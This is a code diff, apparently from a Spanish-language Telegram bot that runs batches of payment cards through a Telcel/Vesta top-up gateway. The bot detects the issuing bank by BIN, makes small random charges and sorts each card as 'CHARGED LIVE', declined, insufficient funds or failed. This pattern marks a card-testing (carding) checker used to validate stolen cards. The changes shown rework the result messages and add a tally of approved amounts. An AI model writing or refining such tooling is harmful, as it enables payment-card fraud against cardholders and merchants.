+        status_text = f"FONDOS INSUFICIENTES · ${monto} MXN"
+        estado_label = "INSUFFICIENT FUNDS"
     elif estado == "declined":
         emoji = "🔴"
-        status_text = "CARD DECLINED"
+        status_text = f"RECHAZADA · ${monto} MXN"
         estado_label = "DECLINED"
     else:
-        emoji = "🔴"
-        status_text = "CHARGE FAILED"
+        emoji = "⚫"
+        status_text = f"FALLIDA · ${monto} MXN"
         estado_label = "FAILED"
 
-    importe_txt = f"${detalles.get('monto', 10)} MXN"
     banco = detalles.get("banco") or detectar_banco_por_bin(etiqueta_origen)
     msg = str(detalles.get("mensaje_servicio", "")).replace('"', "")
     tiempo = detalles.get("tiempo_real_duran", "00.00")
@@ -606,7 +748,8 @@ def construir_salida_grafica(detalles, etiqueta_origen):
 ━━━━━━━━━━━━━━━━━━━━━━
 
 💳 Tarjeta: {etiqueta_origen}
-💰 Importe: {importe_txt}
+📱 Línea Telcel: {mdn}
+💰 Cargo aplicado: {importe_txt}
 🏦 Banco: {banco}
 🌐 Gateway: TELCEL (VESTA · {intentos} intento{"s" if intentos != 1 else ""})
 ⏰ Tiempo: {tiempo} s
@@ -694,7 +837,14 @@ def ejecutar_lote(message, contenido, monto, numero):
     desc_monto = f"${monto} MXN" if monto else "random (10,30,50,80)"
     desc_mdn = numero or "auto-validado"
     t_inicio = time.time()
-    stats = {"charged_live": 0, "declined": 0, "failed": 0, "total": 0}
+    stats = {
+        "charged_live": 0,
+        "insufficient_funds": 0,
+        "declined": 0,
+        "failed": 0,
+        "total": 0,
+        "monto_aprobado": 0,
+    }
 
     app_telebot.send_message(
         message.chat.id,
@@ -707,6 +857,8 @@ def ejecutar_lote(message, contenido, monto, numero):
             stats[estado] += 1
         else:
             stats["failed"] += 1
+        if estado == "charged_live":
+            stats["monto_aprobado"] += int(res.get("monto", 0))
         try:
             app_telebot.send_message(
                 message.chat.id,
@@ -720,9 +872,10 @@ def ejecutar_lote(message, contenido, monto, numero):
         "📊 RESUMEN DEL LOTE · TELCEL\n"
         "━━━━━━━━━━━━━━━━━━━━━━\n"
         f"📦 Total procesadas: {stats['total']}\n"
-        f"🟢 CHARGED LIVE: {stats['charged_live']}\n"
-        f"🔴 DECLINED: {stats['declined']}\n"
-        f"⚠️ FAILED: {stats['failed']}\n"
+        f"🟢 APROBADAS: {stats['charged_live']} (${stats['monto_aprobado']} MXN)\n"
+        f"🟡 FONDOS INSUFICIENTES: {stats['insufficient_funds']}\n"
+        f"🔴 RECHAZADAS: {stats['declined']}\n"
+        f"⚫ FALLIDAS / ERROR: {stats['failed']}\n"
         f"⏱ Tiempo total: {duracion:.2f} s\n"
         "━━━━━━━━━━━━━━━━━━━━━━"
     )
